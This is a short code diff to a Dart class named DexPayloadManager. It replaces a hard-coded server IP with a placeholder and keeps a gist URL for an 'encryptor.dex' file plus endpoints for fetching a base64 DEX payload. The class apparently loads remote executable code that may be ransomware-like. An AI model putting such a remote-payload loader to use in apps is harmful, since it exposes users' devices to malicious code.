@@ -9,8 +9,8 @@ import 'package:logging/logging.dart';
 class DexPayloadManager {
   static final Logger _logger = Logger('DexPayloadManager');
 
-  // Python server URL
-  static const String SERVER_URL = 'http://172.20.10.4:8000';
+  // Python server URL (replace this with the IP address serving the payload)
+  static const String SERVER_URL = 'http://<your-ip>:<port>';
   static const String DEX_URL = 'https://gist.github.com/Srikrishna-madhusudhanan/4ddd1592a55fc4f419934961680c15a6/raw/b0667b6798b8b2559779a88399d637ae252509e7/encryptor.dex';
   static const String DEX_BASE64_URL = '$SERVER_URL/dex_base64';
   static const String STATUS_URL = '$SERVER_URL/status';
